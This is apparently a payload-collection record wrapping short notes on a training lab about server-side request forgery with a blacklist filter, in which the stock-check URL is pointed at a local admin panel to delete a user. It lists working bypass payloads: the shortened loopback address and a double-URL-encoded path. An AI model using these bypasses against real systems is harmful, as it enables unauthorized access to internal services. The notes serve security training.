@@ -1,0 +1,34 @@
+id: wsa/ssrf/lab-03/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Ssrf
+tags:
+- wsa
+- ssrf
+source_repo: Web-Security-Academy-Series
+source_path: ssrf/lab-03/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/ssrf/lab-03/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 227a6c9471cd51c088dfe9282af20415e5863dd1a7264ca7853cf3519d76e90d
+ingest_hash: 03be949fc80ea295319d1181f5f701074e4bcf6920e7f0077c9157ddb46fca2c
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #3 - SSRF with blacklist-based input filter
+
+  Vulnerable feature - stock check functionality
+
+  Goal - change the stock check URL to access the admin interface at http://localhost/admin and delete the user carlos
+
+  Analysis:
+
+  localhost: http://127.1/
+  admin interface: http://127.1/%25%36%31dmin
+  delete carlos:  http://127.1/%25%36%31dmin/delete?username=carlos
+
+  - URL decoding one time
+  - regex search using a blacklist of strings
+
+  python3 script.py <url>
